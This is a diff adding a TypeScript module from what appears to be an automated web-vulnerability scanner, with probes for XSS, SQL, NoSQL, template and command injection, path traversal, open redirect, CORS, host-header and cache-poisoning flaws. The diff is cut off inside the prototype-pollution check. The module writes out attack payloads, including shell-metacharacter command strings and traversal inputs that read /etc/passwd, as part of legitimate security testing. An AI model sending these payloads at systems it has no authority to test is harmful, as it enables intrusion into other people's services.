@@ -1,0 +1,775 @@
+import http from 'node:http';
+import crypto from 'node:crypto';
+import { URL } from 'node:url';
+import { executeHttpTool, type HttpToolContext, type HttpToolParams, type HttpToolResult } from '../tools/http.js';
+import { parseHtmlDocument } from '../tools/recon-intel.js';
+import { redactUrl, sha256 } from '../crypto.js';
+
+export interface TestObservation {
+  status: 'candidate' | 'negative' | 'inconclusive' | 'blocked';
+  vulnClass: string;
+  endpoint: string;
+  method: string;
+  parameter?: string;
+  identity?: string;
+  confidence: 'high' | 'medium' | 'low';
+  summary: string;
+  details: Record<string, unknown>;
+  evidenceTrafficIds: string[];
+  negativeControl?: Record<string, unknown>;
+}
+
+export interface TestActionOutput {
+  ok: boolean;
+  action: string;
+  observations: TestObservation[];
+  data: Record<string, unknown>;
+  text: string;
+  coverage?: Array<{ endpoint: string; method: string; vulnClass: string; identity?: string; status: 'tested' | 'negative' | 'candidate' | 'verified' | 'falsified' | 'blocked' | 'skipped'; result: string; notes?: string; evidenceTrafficIds?: string[] }>;
+}
+
+function canary(prefix = 'drift'): string {
+  return `${prefix}${crypto.randomBytes(5).toString('hex')}`;
+}
+
+function responseSummary(res: HttpToolResult): Record<string, unknown> {
+  const body = res.body ?? '';
+  const headers = res.headers ?? {};
+  let jsonKeys: string[] = [];
+  try {
+    const parsed = JSON.parse(body);
+    if (parsed && typeof parsed === 'object' && !Array.isArray(parsed)) jsonKeys = Object.keys(parsed).slice(0, 50);
+    if (Array.isArray(parsed)) jsonKeys = ['[array]'];
+  } catch { /* not json */ }
+  const contentType = String(headers['content-type'] ?? '');
+  const title = /html/i.test(contentType) ? (body.match(/<title[^>]*>([\s\S]*?)<\/title>/i)?.[1] ?? '').replace(/\s+/g, ' ').trim().slice(0, 160) : '';
+  return {
+    status: res.status ?? null,
+    contentType,
+    title,
+    bytes: res.body_bytes ?? body.length,
+    wireBytes: res.wire_bytes ?? body.length,
+    bodyHash: sha256(body),
+    normalizedBodyHash: sha256(body.replace(/\s+/g, ' ').trim()),
+    jsonKeys,
+    location: headers.location ?? null,
+    cache: { cacheControl: headers['cache-control'] ?? null, age: headers.age ?? null, xCache: headers['x-cache'] ?? null, cfCacheStatus: headers['cf-cache-status'] ?? null },
+    headersSelected: { server: headers.server ?? null, poweredBy: headers['x-powered-by'] ?? null, acao: headers['access-control-allow-origin'] ?? null, acac: headers['access-control-allow-credentials'] ?? null, csp: headers['content-security-policy'] ?? null, xFrameOptions: headers['x-frame-options'] ?? null },
+    trafficId: res.traffic_id ?? null,
+    error: res.error ?? null,
+  };
+}
+
+/** Extract configurable value from response body: "json:path.to.field", "header:name", "regex:pattern", "status". */
+function extractValue(res: HttpToolResult, spec: string): unknown {
+  const body = res.body ?? '';
+  if (spec === 'status') return res.status ?? null;
+  if (spec.startsWith('header:')) return res.headers?.[spec.slice(7).toLowerCase()] ?? null;
+  if (spec.startsWith('regex:')) {
+    const m = body.match(new RegExp(spec.slice(6)));
+    return m ? (m[1] ?? m[0]) : null;
+  }
+  if (spec.startsWith('json:')) {
+    try {
+      let cur: any = JSON.parse(body);
+      for (const part of spec.slice(5).split('.')) {
+        const m = part.match(/^([^\[\]]+)\[(\d+)\]$/);
+        if (m) cur = cur?.[m[1]!]?.[Number(m[2])];
+        else cur = cur?.[part];
+      }
+      return cur === undefined ? null : cur;
+    } catch { return null; }
+  }
+  return null;
+}
+
+function interpolate(input: unknown, vars: Record<string, unknown>): unknown {
+  if (typeof input === 'string') {
+    return input.replace(/\{\{\s*([a-zA-Z0-9_.:-]+)\s*\}\}/g, (_m, k: string) => {
+      const v = vars[k];
+      return v === undefined || v === null ? '' : String(v);
+    });
+  }
+  if (Array.isArray(input)) return input.map((x) => interpolate(x, vars));
+  if (input && typeof input === 'object') {
+    const out: Record<string, unknown> = {};
+    for (const [k, v] of Object.entries(input)) out[k] = interpolate(v, vars);
+    return out;
+  }
+  return input;
+}
+
+function mutateRequest(base: HttpToolParams, param: string, location: string, value: string): HttpToolParams {
+  const out: HttpToolParams = { ...base, headers: { ...(base.headers ?? {}) }, body: base.body ?? undefined };
+  const loc = location.toLowerCase();
+  if (loc === 'query') {
+    const u = new URL(base.url);
+    u.searchParams.set(param, value);
+    out.url = u.toString();
+  } else if (loc === 'path') {
+    out.url = base.url.replace(`{${param}}`, encodeURIComponent(value));
+  } else if (loc === 'header') {
+    out.headers = { ...(out.headers ?? {}), [param]: value };
+  } else if (loc === 'json') {
+    let obj: Record<string, unknown> = {};
+    try { obj = base.body ? JSON.parse(base.body) as Record<string, unknown> : {}; } catch { obj = {}; }
+    obj[param] = value;
+    out.body = JSON.stringify(obj);
+    out.headers = { ...(out.headers ?? {}), 'content-type': 'application/json' };
+  } else {
+    // form body
+    out.body = `${param}=${encodeURIComponent(value)}`;
+    out.headers = { ...(out.headers ?? {}), 'content-type': 'application/x-www-form-urlencoded' };
+  }
+  return out;
+}
+
+function pathOf(url: string): string {
+  try { return new URL(url).pathname; } catch { return url; }
+}
+
+async function send(ctx: HttpToolContext, params: HttpToolParams): Promise<HttpToolResult> {
+  return executeHttpTool(params, ctx);
+}
+
+function rawEvidence(res: HttpToolResult): string[] {
+  return res.traffic_ids?.length ? res.traffic_ids : res.traffic_id ? [res.traffic_id] : [];
+}
+
+const SQL_ERROR_RE = /(?:SQL syntax|mysql_fetch|mysqli?|ORA-\d{4,}|PostgreSQL|PG::|SQLite\/JDBC|sqlite3\.OperationalError|unclosed quotation mark|quoted string not properly terminated|You have an error in your SQL syntax|syntax error at or near|SequelizeDatabaseError|PrismaClientKnownRequestError|ODBC SQL Server Driver)/i;
+
+const XSS_CANARY_PAYLOADS = (c: string) => [
+  `<svg/onload=window.__driftXss_${c}=1>`,
+  `"><img src=x onerror="window.__driftXss_${c}=1">`,
+  `'><script>window.__driftXss_${c}=1</script>`,
+  `javascript:window.__driftXss_${c}=1`,
+];
+
+async function xssScan(url: string, args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
+  const method = String(args.method ?? 'GET').toUpperCase();
+  const param = String(args.parameter ?? '').trim();
+  const locations = param ? [String(args.location ?? 'query')] : (Array.isArray(args.parameters) ? [] : ['query']);
+  const params = param ? [{ name: param, location: locations[0]! }] : Array.isArray(args.parameters) ? (args.parameters as Array<Record<string, string>>).map((p) => ({ name: String(p.name), location: String(p.location ?? 'query') })) : [];
+  if (!params.length) {
+    const baseRes = await send(ctx, { method: 'GET', url });
+    const parsed = parseHtmlDocument(baseRes.body ?? '', baseRes.final_url ?? url);
+    for (const p of parsed.parameters.slice(0, 30)) params.push({ name: p.name, location: p.kind === 'form' ? 'body' : 'query' });
+    if (!params.length) params.push({ name: 'q', location: 'query' });
+  }
+  const baseURL = new URL(url);
+  if (!param) for (const p of params) if (p.location === 'query') baseURL.searchParams.set(p.name, 'driftBaseline');
+  const baseReq: HttpToolParams = { method, url: baseURL.toString(), body: args.body as string | undefined, headers: args.headers as Record<string, string> | undefined, session: args.session as string | undefined, follow_redirects: false };
+  const observations: TestObservation[] = [];
+  const coverage: NonNullable<TestActionOutput['coverage']> = [];
+  for (const p of params.slice(0, 12)) {
+    const baselineValue = `driftBase${canary('b')}`;
+    const baselineReq = mutateRequest(baseReq, p.name, p.location, baselineValue);
+    const baseline = await send(ctx, baselineReq);
+    const baselineText = baseline.body ?? '';
+    const safePayloads = XSS_CANARY_PAYLOADS(canary('x')).map((x) => x.replace(/__driftXss_([a-z0-9]+)/g, (_m, id) => `__driftXss_${id}`));
+    let candidate: TestObservation | null = null;
+    let reflectedEncoded: string | null = null;
+    for (const payload of safePayloads) {
+      const attackReq = mutateRequest(baseReq, p.name, p.location, payload);
+      const res = await send(ctx, attackReq);
+      const body = res.body ?? '';
+      const marker = payload.match(/__driftXss_[a-z0-9]+/)?.[0] ?? '';
+      const markerInBody = Boolean(marker && body.includes(marker));
+      const idx = markerInBody ? body.indexOf(marker) : -1;
+      const around = idx >= 0 ? body.slice(Math.max(0, idx - 180), idx + marker.length + 80) : '';
+      // Require the unencoded dangerous payload itself to appear verbatim; entity-encoded reflections (e.g. &lt;script&gt;) must not count.
+      const payloadIsMarkup = /<[a-z!]|on\w+\s*=/i.test(payload);
+      const rawDangerous = Boolean(marker && markerInBody && payloadIsMarkup && body.includes(payload));
+      if (rawDangerous) {
+        // Determine reflection context using surrounding bytes.
+        const context = /<script/i.test(around) ? 'script' : /<[a-z]+[^>]*$/i.test(around.slice(0, around.indexOf(marker))) || /on\w+\s*=/i.test(around) ? 'html-attribute/event' : 'raw-html';
+        candidate = {
+          status: 'candidate', vulnClass: 'xss', endpoint: baseURL.origin + baseURL.pathname, method, parameter: p.name,
+          confidence: context === 'raw-html' || context === 'script' ? 'high' : 'medium',
+          summary: `Unencoded HTML/JS payload reflected in ${context} context for parameter "${p.name}".`,
+          details: { context, payloadSent: payload, marker, reflectedSnippet: around.slice(0, 500), baselineStatus: baseline.status, attackStatus: res.status, baselineBytes: baseline.body_bytes, attackBytes: res.body_bytes },
+          evidenceTrafficIds: [...rawEvidence(baseline), ...rawEvidence(res)],
+          negativeControl: { baselineStatus: baseline.status, baselineBytes: baseline.body_bytes, markerPresentWithBaseline: baselineText.includes(marker), encodedComparison: body.includes('&lt;svg') || body.includes('&lt;img') },
+        };
+        break;
+      }
+      if (markerInBody) reflectedEncoded = body.includes('&lt;') || body.includes('&#') ? 'html-encoded' : 'reflected-without-script-execution';
+    }
+    if (!candidate) {
+      observations.push({
+        status: 'negative', vulnClass: 'xss', endpoint: baseURL.origin + baseURL.pathname, method, parameter: p.name, confidence: 'medium',
+        summary: reflectedEncoded ? `Parameter "${p.name}" reflects marker (${reflectedEncoded}) but executable HTML/event payload was not observed raw.` : `No reflection of XSS canary payloads for parameter "${p.name}".`,
+        details: { testedPayloads: safePayloads.length, reflection: reflectedEncoded, baselineStatus: baseline.status },
+        evidenceTrafficIds: rawEvidence(baseline), negativeControl: { baselineStatus: baseline.status, baselineBytes: baseline.body_bytes },
+      });
+    } else observations.push(candidate);
+    coverage.push({ endpoint: baseURL.origin + baseURL.pathname, method, vulnClass: 'xss', identity: String(args.session ?? 'default'), status: candidate ? 'candidate' : 'negative', result: candidate ? 'reflected-raw' : 'no-raw-reflection', notes: `parameter=${p.name}`, evidenceTrafficIds: candidate?.evidenceTrafficIds.slice(-1) ?? rawEvidence(baseline) });
+  }
+  const cands = observations.filter((o) => o.status === 'candidate');
+  return { ok: true, action: 'xss_scan', observations, coverage, data: { url, testedParameters: params.length, candidates: cands.length, results: observations.map((o) => ({ parameter: o.parameter, status: o.status, summary: o.summary, evidenceTrafficIds: o.evidenceTrafficIds })) }, text: `XSS scan tested ${params.length} parameter(s) on ${url}: ${cands.length} candidate(s), ${observations.length - cands.length} negative. Use drift_save_finding with the cited traffic IDs after manual/browser confirmation.` };
+}
+
+async function injectionScan(action: string, url: string, args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
+  const method = String(args.method ?? 'GET').toUpperCase();
+  const param = String(args.parameter ?? '').trim();
+  if (!param) throw new Error('parameter is required');
+  const location = String(args.location ?? 'query');
+  if (location === 'body' || location === 'json') {
+    if (!args.body && method === 'GET') throw new Error(`method POST (or body) is required for ${location} parameter testing`);
+  }
+  const base: HttpToolParams = { method, url, body: args.body as string | undefined, headers: args.headers as Record<string, string> | undefined, session: args.session as string | undefined, follow_redirects: false };
+  const baselines = ['driftBaseline1', 'driftBaseline2'];
+  const baselineResults: HttpToolResult[] = [];
+  for (const b of baselines) baselineResults.push(await send(ctx, mutateRequest(base, param, location, b)));
+  const base0 = baselineResults[0]!;
+  const baseText = base0.body ?? '';
+  const endpoint = pathOf(base0.final_url ?? url);
+  const observations: TestObservation[] = [];
+  const coverage: NonNullable<TestActionOutput['coverage']> = [];
+  let vulnClass = 'injection';
+  let payloads: string[] = [];
+  let check: (res: HttpToolResult, payload: string) => { hit: boolean; confidence: 'high' | 'medium' | 'low'; detail: string; extra?: Record<string, unknown> } = () => ({ hit: false, confidence: 'low', detail: '' });
+  let summaryPrefix = '';
+  const c = canary('inj');
+  if (action === 'sqli_scan') {
+    vulnClass = 'sqli';
+    payloads = [`'`, `"`, `')`, `' OR '1'='1`, `' AND '1'='1`, `' AND '1'='2`, `1' AND '1'='1`, `1' AND '1'='2`, `'||(SELECT '1')||'`, `');SELECT pg_sleep(1)--`];
+    check = (res, payload) => {
+      const body = res.body ?? '';
+      const err = body.match(SQL_ERROR_RE)?.[0];
+      if (err) return { hit: true, confidence: 'high', detail: `Database error signature "${err}" appeared only after SQLi payload.`, extra: { errorSignature: err } };
+      // Boolean differential: compare payloads that differ only by boolean condition.
+      return { hit: false, confidence: 'low', detail: '' };
+    };
+    summaryPrefix = 'SQL injection';
+  } else if (action === 'ssti_scan') {
+    vulnClass = 'ssti';
+    const a = 123 + Math.floor(Math.random() * 700);
+    const b = 43 + Math.floor(Math.random() * 60);
+    const product = a * b;
+    payloads = ['{{' + a + '*' + b + '}}', '${' + a + '*' + b + '}', '<%= ' + a + '*' + b + ' %>', '#{' + a + '*' + b + '}', '${' + '{' + a + '*' + b + '}}', '{{=' + a + '*' + b + '}}'];
+    check = (res, payload) => {
+      const body = res.body ?? '';
+      if (body.includes(String(product)) && !body.includes(payload) && !baseText.includes(String(product))) {
+        return { hit: true, confidence: 'high', detail: `Template arithmetic payload evaluated: response contains ${product} (${a}*${b}) and not the literal payload.`, extra: { expected: product, payload } };
+      }
+      return { hit: false, confidence: 'low', detail: '' };
+    };
+    summaryPrefix = 'Server-side template injection';
+  } else if (action === 'command_injection') {
+    vulnClass = 'command_injection';
+    const marker = canary('cmd');
+    // Quote-split marker: the shell concatenates adjacent quoted strings into the contiguous marker, while a reflected/sanitized
+    // copy of the payload still contains the quote characters and therefore does not contain the marker verbatim.
+    const splitMarker = `${marker.slice(0, 3)}''${marker.slice(3)}`;
+    payloads = [`; echo ${splitMarker}; #`, `| echo ${splitMarker} |`, `$(echo ${splitMarker})`, '`echo ' + splitMarker + '`', `& echo ${splitMarker} &`];
+    check = (res, payload) => {
+      const body = res.body ?? '';
+      // The marker never appears literally in the request (it is quote-split), so its contiguous presence in the response
+      // proves shell execution rather than reflection/sanitization of the input.
+      if (!payload.includes(marker) && body.includes(marker) && !baseText.includes(marker)) {
+        return { hit: true, confidence: 'high', detail: `Harmless command output marker ${marker} appeared in response after shell metacharacter payload; the literal marker was not present in the request (quote-split), proving execution rather than reflection.`, extra: { marker } };
+      }
+      return { hit: false, confidence: 'low', detail: '' };
+    };
+    summaryPrefix = 'Command injection';
+  } else if (action === 'path_traversal') {
+    vulnClass = 'path_traversal';
+    payloads = ['../../../../etc/passwd', '....//....//....//....//etc/passwd', '..%2f..%2f..%2f..%2fetc%2fpasswd', '..\\..\\..\\..\\windows\\win.ini', '/etc/passwd'];
+    check = (res, payload) => {
+      const body = res.body ?? '';
+      if (!baseText.includes('root:x:0:0:') && (body.includes('root:x:0:0:') || body.includes('[fonts]') || body.includes('[extensions]'))) {
+        return { hit: true, confidence: 'high', detail: `Sensitive local file signature appeared in response for traversal payload "${payload}" (response was not present in baseline).`, extra: { payload, signature: body.includes('root:x:0:0:') ? '/etc/passwd' : 'win.ini' } };
+      }
+      return { hit: false, confidence: 'low', detail: '' };
+    };
+    summaryPrefix = 'Path traversal';
+  } else if (action === 'nosqli_scan') {
+    vulnClass = 'nosqli';
+    payloads = ['{"$ne":null}', '{"$gt":""}', "' || '1'=='1", "' || sleep(1000) || '", '[$ne]=1', '{"$regex":".*"}'];
+    check = (res, payload) => {
+      const body = res.body ?? '';
+      const baseStatus = base0.status;
+      const statusDiff = res.status !== baseStatus && res.status !== undefined && res.status !== null;
+      const json = (() => { try { return JSON.parse(body); } catch { return null; } })();
+      const baseJson = (() => { try { return JSON.parse(baseText); } catch { return null; } })();
+      const dataChange = json && baseJson && JSON.stringify(json) !== JSON.stringify(baseJson);
+      if (statusDiff && res.status === 200 && baseStatus && baseStatus >= 400) return { hit: true, confidence: 'medium', detail: `NoSQL operator payload changed HTTP ${baseStatus} → 200; verify auth bypass/data exposure impact.`, extra: { payload } };
+      if (dataChange && payload.includes('$ne') && json && (Array.isArray(json) ? json.length : Object.keys(json).length) > 0 && baseStatus && baseStatus >= 400) return { hit: true, confidence: 'medium', detail: 'NoSQL operator payload returned JSON data where baseline errored.', extra: { payload } };
+      return { hit: false, confidence: 'low', detail: '' };
+    };
+    summaryPrefix = 'NoSQL injection';
+  } else throw new Error(`Unsupported injection action: ${action}`);
+  for (const payload of payloads) {
+    const res = await send(ctx, mutateRequest(base, param, location, payload));
+    const verdict = check(res, payload);
+    if (verdict.hit) {
+      observations.push({
+        status: 'candidate', vulnClass, endpoint, method, parameter: param, confidence: verdict.confidence,
+        summary: `${summaryPrefix} candidate for "${param}": ${verdict.detail}`,
+        details: { payload, ...(verdict.extra ?? {}), baselineStatus: base0.status, attackStatus: res.status, baselineBytes: base0.body_bytes, attackBytes: res.body_bytes },
+        evidenceTrafficIds: [...rawEvidence(base0), ...rawEvidence(res)],
+        negativeControl: { baselineStatus: base0.status, baselineBodyHash: responseSummary(base0).bodyHash, attackStatus: res.status, attackBodyHash: responseSummary(res).bodyHash },
+      });
+      coverage.push({ endpoint, method, vulnClass, identity: String(args.session ?? 'default'), status: 'candidate', result: verdict.detail.slice(0, 180), notes: `parameter=${param}`, evidenceTrafficIds: rawEvidence(res) });
+      break;
+    }
+  }
+  // Boolean-based differential for SQLi: compare true/false variants statistically.
+  if (action === 'sqli_scan' && !observations.some((o) => o.status === 'candidate')) {
+    const pairs: Array<[string, string, string]> = [
+      [`' AND '1'='1`, `' AND '1'='2`, 'quote boolean pair'],
+      [`1 AND 1=1`, `1 AND 1=2`, 'numeric boolean pair'],
+    ];
+    for (const [tPayload, fPayload, label] of pairs) {
+      const tRes = await send(ctx, mutateRequest(base, param, location, tPayload));
+      const fRes = await send(ctx, mutateRequest(base, param, location, fPayload));
+      const tSum = responseSummary(tRes); const fSum = responseSummary(fRes);
+      const baseline2 = baselineResults[1] ?? base0;
+      const bSum = responseSummary(baseline2);
+      const stable = JSON.stringify(bSum.bodyHash) === JSON.stringify(responseSummary(base0).bodyHash) || (base0.body_bytes === baseline2.body_bytes && base0.status === baseline2.status);
+      const divergence = tSum.status === fSum.status && (tSum.bodyHash !== fSum.bodyHash) && (Math.abs(Number(tSum.bytes) - Number(fSum.bytes)) > 10 || tSum.status !== base0.status);
+      const tooNoisy = responseSummary(base0).bodyHash !== responseSummary(baseline2).bodyHash && Math.abs(Number(base0.body_bytes) - Number(baseline2.body_bytes)) > 5;
+      if (stable && !tooNoisy && divergence && tSum.bodyHash === bSum.bodyHash) {
+        observations.push({
+          status: 'candidate', vulnClass: 'sqli', endpoint, method, parameter: param, confidence: 'medium',
+          summary: `SQL boolean differential (${label}): true-condition response matches baseline (${tSum.bytes} bytes) while false-condition differs (${fSum.bytes} bytes).`,
+          details: { truePayload: tPayload, falsePayload: fPayload, trueSummary: tSum, falseSummary: fSum, baselineSummary: bSum },
+          evidenceTrafficIds: [...rawEvidence(base0), ...rawEvidence(tRes), ...rawEvidence(fRes)],
+          negativeControl: { baselineStatus: base0.status, baselineStable: stable, baseline1Bytes: base0.body_bytes, baseline2Bytes: baseline2.body_bytes },
+        });
+        coverage.push({ endpoint, method, vulnClass, identity: String(args.session ?? 'default'), status: 'candidate', result: 'boolean-differential', notes: `parameter=${param}`, evidenceTrafficIds: [...rawEvidence(tRes), ...rawEvidence(fRes)] });
+        break;
+      }
+    }
+  }
+  if (!observations.length) {
+    observations.push({
+      status: 'negative', vulnClass, endpoint, method, parameter: param, confidence: 'medium',
+      summary: `No ${summaryPrefix.toLowerCase()} indicators observed for "${param}" across ${payloads.length} controlled payloads (baseline control matched).`,
+      details: { testedPayloads: payloads.length, baselineStatus: base0.status, baselineBytes: base0.body_bytes },
+      evidenceTrafficIds: rawEvidence(base0),
+      negativeControl: { baselineStatus: base0.status, baselineBodyHash: responseSummary(base0).bodyHash },
+    });
+    coverage.push({ endpoint, method, vulnClass, identity: String(args.session ?? 'default'), status: 'negative', result: 'no-indicator', notes: `parameter=${param}`, evidenceTrafficIds: rawEvidence(base0) });
+  }
+  const cands = observations.filter((o) => o.status === 'candidate');
+  return { ok: true, action, observations, coverage, data: { url, endpoint, parameter: param, method, location, testedPayloads: payloads.length, candidates: cands.length, baseline: responseSummary(base0), results: observations.map((o) => ({ status: o.status, confidence: o.confidence, summary: o.summary, payload: o.details.payload, evidenceTrafficIds: o.evidenceTrafficIds })) }, text: `${action} on ${url} parameter "${param}": ${cands.length} candidate(s), ${observations.length - cands.length} negative.` };
+}
+
+async function genericScan(action: string, url: string, args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
+  const method = String(args.method ?? 'GET').toUpperCase();
+  const baseReq: HttpToolParams = { method, url, body: args.body as string | undefined, headers: args.headers as Record<string, string> | undefined, session: args.session as string | undefined, follow_redirects: false };
+  const observations: TestObservation[] = [];
+  const coverage: NonNullable<TestActionOutput['coverage']> = [];
+  const endpoint = pathOf(url);
+  if (action === 'open_redirect') {
+    const params = Array.isArray(args.parameters) ? (args.parameters as string[]) : args.parameter ? [String(args.parameter)] : ['next', 'redirect', 'url', 'return', 'returnUrl', 'redirect_uri', 'continue', 'dest', 'target', 'to', 'callback'];
+    const c = canary('rd');
+    const attackUrl = `https://${c}.example/redirect-proof`;
+    for (const param of params.slice(0, 12)) {
+      const res = await send(ctx, mutateRequest(baseReq, param, String(args.location ?? 'query'), attackUrl));
+      const loc = String(res.headers?.location ?? '');
+      const body = res.body ?? '';
+      const redirected = loc.includes(`${c}.example`) && [301, 302, 303, 307, 308].includes(res.status ?? 0);
+      const metaOrJs = !redirected && body.includes(`${c}.example`) && /(?:location\s*=|location\.href|http-equiv=["']refresh)/i.test(body);
+      if (redirected || metaOrJs) {
+        observations.push({ status: 'candidate', vulnClass: 'open_redirect', endpoint, method, parameter: param, confidence: redirected ? 'high' : 'medium', summary: `${redirected ? 'HTTP redirect' : 'Client-side redirect'} to attacker-controlled host via "${param}".`, details: { payload: attackUrl, status: res.status, location: loc || null, evidenceSnippet: metaOrJs ? body.slice(0, 300) : undefined }, evidenceTrafficIds: rawEvidence(res), negativeControl: { sameSiteLocation: !redirected } });
+        coverage.push({ endpoint, method, vulnClass: 'open_redirect', status: 'candidate', result: 'external-redirect', notes: `parameter=${param}`, evidenceTrafficIds: rawEvidence(res) });
+        break;
+      }
+    }
+  } else if (action === 'cors') {
+    const origins = Array.isArray(args.origins) ? (args.origins as string[]) : [`https://${canary('cors')}.example`, 'null'];
+    for (const origin of origins) {
+      const res = await send(ctx, { ...baseReq, headers: { ...(baseReq.headers ?? {}), Origin: origin } });
+      const acao = res.headers?.['access-control-allow-origin'] ?? '';
+      const acac = String(res.headers?.['access-control-allow-credentials'] ?? '').toLowerCase();
+      const reflected = acao === origin;
+      const wildcardCreds = acao === '*' && acac === 'true';
+      if ((reflected && acac === 'true') || wildcardCreds) {
+        observations.push({ status: 'candidate', vulnClass: 'cors', endpoint, method, confidence: 'high', summary: `CORS reflects ${origin === 'null' ? 'null' : 'arbitrary'} origin with credentials enabled. Validate whether authenticated sensitive data is readable cross-origin.`, details: { origin, acao, acac, status: res.status }, evidenceTrafficIds: rawEvidence(res) });
+        coverage.push({ endpoint, method, vulnClass: 'cors', status: 'candidate', result: 'reflected-origin-with-credentials', evidenceTrafficIds: rawEvidence(res) });
+        break;
+      }
+    }
+    if (!observations.length) {
+      observations.push({ status: 'negative', vulnClass: 'cors', endpoint, method, confidence: 'medium', summary: 'No arbitrary-origin reflection with credentials observed.', details: { originsTested: origins }, evidenceTrafficIds: [], negativeControl: { origins } });
+      coverage.push({ endpoint, method, vulnClass: 'cors', status: 'negative', result: 'no-reflected-credentials', evidenceTrafficIds: [] });
+    }
+  } else if (action === 'host_header') {
+    const c = canary('hh');
+    const payloadHost = `${c}.example`;
+    const headerSets: Array<Record<string, string>> = [{ Host: payloadHost }, { 'X-Forwarded-Host': payloadHost }, { 'X-Forwarded-Server': payloadHost }, { Forwarded: `host=${payloadHost};proto=https` }, { 'X-Original-Host': payloadHost }];
+    for (const hdrs of headerSets) {
+      const res = await send(ctx, { ...baseReq, headers: { ...(baseReq.headers ?? {}), ...hdrs } });
+      const body = res.body ?? '';
+      const loc = String(res.headers?.location ?? '');
+      if (body.includes(payloadHost) || loc.includes(payloadHost)) {
+        observations.push({ status: 'candidate', vulnClass: 'host_header', endpoint, method, confidence: 'medium', summary: `Injected host header (${Object.keys(hdrs)[0]}) was reflected in the response; assess cache poisoning, password-reset or absolute-URL impact.`, details: { header: hdrs, reflectedIn: loc.includes(payloadHost) ? 'location' : 'body', status: res.status }, evidenceTrafficIds: rawEvidence(res) });
+        coverage.push({ endpoint, method, vulnClass: 'host_header', status: 'candidate', result: 'host-header-reflected', evidenceTrafficIds: rawEvidence(res) });
+        break;
+      }
+    }
+  } else if (action === 'cache_probe') {
+    const c = canary('cache');
+    const poisonHeaders = [`X-Forwarded-Host: ${c}.example`, `X-Forwarded-Scheme: http`, `X-Original-URL: /${c}`, `X-Rewrite-URL: /${c}`];
+    const baseline = await send(ctx, baseReq);
+    for (const rawHeader of poisonHeaders) {
+      const idx = rawHeader.indexOf(':');
+      const hdr = { [rawHeader.slice(0, idx).trim()]: rawHeader.slice(idx + 1).trim() };
+      const res = await send(ctx, { ...baseReq, headers: { ...(baseReq.headers ?? {}), ...hdr } });
+      const body = res.body ?? '';
+      const reflected = body.includes(c) || String(res.headers?.location ?? '').includes(c);
+      if (reflected && res.status === 200) {
+        observations.push({ status: 'candidate', vulnClass: 'cache_poisoning', endpoint, method, confidence: 'medium', summary: `Unkeyed header ${Object.keys(hdr)[0]} reflected in a 200 response; test shared-cache poisoning with a cache-buster and sequential requests.`, details: { header: hdr, status: res.status, cacheHeaders: { age: res.headers?.age, xCache: res.headers?.['x-cache'], cfCacheStatus: res.headers?.['cf-cache-status'] } }, evidenceTrafficIds: [...rawEvidence(baseline), ...rawEvidence(res)] });
+        coverage.push({ endpoint, method, vulnClass: 'cache_poisoning', status: 'candidate', result: 'unkeyed-header-reflected', evidenceTrafficIds: rawEvidence(res) });
+        break;
+      }
+    }
+    // Cache deception: compare authenticated path vs path with static extension under same session (if provided).
+    if (args.deception_paths && Array.isArray(args.deception_paths)) {
+      for (const p of (args.deception_paths as string[]).slice(0, 5)) {
+        const target = new URL(p, url).toString();
+        const res = await send(ctx, { ...baseReq, url: target });
+        const body = res.body ?? '';
+        if (res.status === 200 && /text\/html/.test(String(res.headers?.['content-type'] ?? '')) && body.length > 500) {
+          observations.push({ status: 'candidate', vulnClass: 'cache_deception', endpoint: target, method, confidence: 'low', summary: `Path ${p} returned a 200 HTML body with sensitive-looking content and static extension — verify cacheability and authenticated data exposure.`, details: { path: p, bytes: res.body_bytes, cacheHeaders: { cacheControl: res.headers?.['cache-control'], xCache: res.headers?.['x-cache'] } }, evidenceTrafficIds: rawEvidence(res) });
+          coverage.push({ endpoint: target, method, vulnClass: 'cache_deception', status: 'candidate', result: 'static-extension-html', evidenceTrafficIds: rawEvidence(res) });
+        }
+      }
+    }
+    if (!observations.length) {
+      observations.push({ status: 'negative', vulnClass: 'cache_poisoning', endpoint, method, confidence: 'low', summary: 'No unkeyed header reflection observed in single-request probe. Shared-cache testing requires production-like cache behavior and cache-busting controls.', details: { poisonHeadersTested: poisonHeaders.length }, evidenceTrafficIds: rawEvidence(baseline) });
+      coverage.push({ endpoint, method, vulnClass: 'cache_poisoning', status: 'negative', result: 'no-single-request-reflection', evidenceTrafficIds: rawEvidence(baseline) });
+    }
+  } else if (action === 'hpp') {
+    const param = String(args.parameter ?? '').trim();
+    if (!param) throw new Error('parameter is required for hpp');
+    const a = `driftA${canary('a')}`; const b = `driftB${canary('b')}`;
+    const single = await send(ctx, mutateRequest(baseReq, param, String(args.location ?? 'query'), a));
+    const u = new URL(url); u.searchParams.append(param, a); u.searchParams.append(param, b);
+    const dup = await send(ctx, { ...baseReq, url: u.toString() });
+    const singleBody = single.body ?? ''; const dupBody = dup.body ?? '';
+    if (singleBody !== dupBody && (dupBody.includes(b) || dupBody.includes(a) && !singleBody.includes(b))) {
+      observations.push({ status: 'candidate', vulnClass: 'hpp', endpoint, method, parameter: param, confidence: 'low', summary: `Duplicate parameter handling differs (single vs repeated "${param}"); review whether second value overrides authorization or validates inconsistently.`, details: { singleStatus: single.status, duplicateStatus: dup.status, singleBytes: single.body_bytes, duplicateBytes: dup.body_bytes, containsSecondValue: dupBody.includes(b) }, evidenceTrafficIds: [...rawEvidence(single), ...rawEvidence(dup)] });
+      coverage.push({ endpoint, method, vulnClass: 'hpp', status: 'candidate', result: 'parameter-differential', notes: `parameter=${param}`, evidenceTrafficIds: rawEvidence(dup) });
+    } else {
+      observations.push({ status: 'negative', vulnClass: 'hpp', endpoint, method, parameter: param, confidence: 'medium', summary: 'No observable duplicate-parameter differential for the tested value.', details: {}, evidenceTrafficIds: [...rawEvidence(single), ...rawEvidence(dup)] });
+      coverage.push({ endpoint, method, vulnClass: 'hpp', status: 'negative', result: 'no-differential', notes: `parameter=${param}`, evidenceTrafficIds: rawEvidence(dup) });
+    }
+  } else if (action === 'prototype_pollution') {
+    const c = canary('pp');
+    const payloads = [`__proto__[${c}]=1`, `constructor[prototype][${c}]=1`, `__proto__.${c}=1`];
+    const baseline = await send(ctx, baseReq);
+    let hit = false;
+    for (const payload of payloads) {
+      const loc = String(args.location ?? 'query');
+      const res = await send(ctx, mutateRequest(baseReq, payload.split('=')[0]!, loc, payload.split('=')[1] ?? '1'));
+      const body = res.body ?? '';
+      const json = (() => { try { return JSON.parse(body); } catch { return null; } })();
